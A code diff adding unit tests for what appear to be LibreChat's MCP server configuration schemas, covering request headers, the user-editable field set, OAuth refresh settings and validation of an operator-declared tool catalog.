+        oauth: {
+          audience: 'https://api.example.com',
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.forward_audience_on_refresh).toBeUndefined();
+      }
+    });
+  });
+});
+
+describe('requestHeaders', () => {
+  it('accepts the operator map on remote transports', () => {
+    const result = StreamableHTTPOptionsSchema.safeParse({
+      type: 'streamable-http',
+      url: 'https://mcp.example.com/mcp',
+      headers: { Authorization: 'Bearer token' },
+      requestHeaders: { 'X-Conversation-Id': '{{LIBRECHAT_BODY_CONVERSATIONID}}' },
+    });
+
+    expect(result.success).toBe(true);
+    if (result.success) {
+      expect(result.data.requestHeaders).toEqual({
+        'X-Conversation-Id': '{{LIBRECHAT_BODY_CONVERSATIONID}}',
+      });
+      expect(result.data.headers).toEqual({ Authorization: 'Bearer token' });
+    }
+  });
+
+  it('rejects non-string header values', () => {
+    const result = StreamableHTTPOptionsSchema.safeParse({
+      type: 'streamable-http',
+      url: 'https://mcp.example.com/mcp',
+      requestHeaders: { 'X-Conversation-Id': 42 },
+    });
+
+    expect(result.success).toBe(false);
+  });
+
+  it('is optional, leaving existing configurations unchanged', () => {
+    const result = StreamableHTTPOptionsSchema.safeParse({
+      type: 'streamable-http',
+      url: 'https://mcp.example.com/mcp',
+    });
+
+    expect(result.success).toBe(true);
+    if (result.success) {
+      expect(result.data.requestHeaders).toBeUndefined();
+    }
+  });
+});
+
+describe('MCP_USER_INPUT_FIELDS', () => {
+  it('includes the expected user-input fields and excludes server-managed ones', () => {
+    // Sanity check on the schema-derived field set. This is the comparison
+    // surface for the OBO lockdown check in updateMCPServerController; if it
+    // drifts unexpectedly, the lockdown could miss a new field. Add new
+    // entries here when you add new user-input fields to the schema.
+    expect(MCP_USER_INPUT_FIELDS.has('type')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('url')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('title')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('description')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('iconPath')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('oauth')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('apiKey')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('obo')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('proxy')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('headers')).toBe(true);
+    expect(MCP_USER_INPUT_FIELDS.has('requestHeaders')).toBe(true);
+
+    // Server-managed fields should NOT be in this set — they're stripped by
+    // omitServerManagedFields() before MCPServerUserInputSchema is built.
+    expect(MCP_USER_INPUT_FIELDS.has('startup')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('timeout')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('chatMenu')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('requiresOAuth')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('customUserVars')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('oauth_headers')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('oauthPrompt')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('oauthToolCatalog')).toBe(false);
+
+    // Stdio is intentionally excluded from MCPServerUserInputSchema (security
+    // posture), so its transport-only fields should not be in the set either.
+    expect(MCP_USER_INPUT_FIELDS.has('command')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('args')).toBe(false);
+    expect(MCP_USER_INPUT_FIELDS.has('env')).toBe(false);
+  });
+});
+
+describe('OAuth coordination rollout configuration', () => {
+  const server = { type: 'sse', url: 'https://mcp.example.com' };
+  it('leaves coordination disabled unless explicitly enabled', () => {
+    expect(MCPOptionsSchema.parse(server).oauthRefreshCoordination).not.toBe(true);
+    expect(
+      MCPOptionsSchema.parse({ ...server, oauthRefreshCoordination: true })
+        .oauthRefreshCoordination,
+    ).toBe(true);
+  });
+  it.each([0, -1, 1.5, 840001])(
+    'rejects an invalid persistence wait %s',
+    (oauthPersistenceWaitTimeout) => {
+      expect(MCPOptionsSchema.safeParse({ ...server, oauthPersistenceWaitTimeout }).success).toBe(
+        false,
+      );
+    },
+  );
+  it('accepts a longer publication wait and keeps coordination admin-managed', () => {
+    expect(
+      MCPOptionsSchema.parse({ ...server, oauthPersistenceWaitTimeout: 90000 })
+        .oauthPersistenceWaitTimeout,
+    ).toBe(90000);
+    const user = MCPServerUserInputSchema.parse({
+      ...server,
+      oauthRefreshCoordination: true,
+      oauthPersistenceWaitTimeout: 90000,
+    });
+    expect(user).not.toHaveProperty('oauthRefreshCoordination');
+    expect(user).not.toHaveProperty('oauthPersistenceWaitTimeout');
+  });
+});
+
+describe('oauthToolCatalog', () => {
+  const server = {
+    type: 'streamable-http',
+    url: 'https://mcp.example.com/mcp',
+    oauthPrompt: 'on_use',
+  };
+  const catalog = [
+    {
+      name: 'read_sheet',
+      description: 'Read the values in a spreadsheet range',
+      inputSchema: {
+        type: 'object',
+        properties: { range: { type: 'string', enum: ['A1', 'B2'] } },
+        required: ['range'],
+      },
+    },
+  ];
+
+  it('accepts an operator-declared catalog', () => {
+    expect(
+      MCPOptionsSchema.parse({ ...server, oauthToolCatalog: catalog }).oauthToolCatalog,
+    ).toEqual(catalog);
+  });
+
+  it('rejects schema keywords it cannot carry instead of dropping them', () => {
+    const nested = [
+      {
+        name: 'read_sheet',
+        inputSchema: {
+          type: 'object',
+          properties: { range: { type: 'object', properties: { a1: { type: 'string' } } } },
+        },
+      },
+    ];
+    expect(MCPOptionsSchema.safeParse({ ...server, oauthToolCatalog: nested }).success).toBe(false);
+  });
+
+  it.each([
+    ['an unknown type', { type: 'strng' }],
+    ['an empty type list', { type: [] }],
+    ['an empty enum', { type: 'string', enum: [] }],
+  ])('rejects a property with %s', (_label, property) => {
+    const invalid = [
+      { name: 'read_sheet', inputSchema: { type: 'object', properties: { range: property } } },
+    ];
+    expect(MCPOptionsSchema.safeParse({ ...server, oauthToolCatalog: invalid }).success).toBe(
+      false,
+    );
+  });
+
+  it('rejects a misspelled catalog entry key', () => {
+    const typo = [{ name: 'read_sheet', input_schema: { type: 'object' } }];
+    expect(MCPOptionsSchema.safeParse({ ...server, oauthToolCatalog: typo }).success).toBe(false);
+  });
+
+  it('rejects an input schema that is not an object schema', () => {
+    const invalid = [{ name: 'read_sheet', inputSchema: { type: 'string' } }];
+    expect(MCPOptionsSchema.safeParse({ ...server, oauthToolCatalog: invalid }).success).toBe(
+      false,
+    );
+  });
+
+  it('is not part of the user-managed server schema', () => {
+    const parsed = MCPServerUserInputSchema.parse({ ...server, oauthToolCatalog: catalog });
+    expect(parsed).not.toHaveProperty('oauthToolCatalog');
+    expect(parsed).not.toHaveProperty('oauthPrompt');
   });
 });
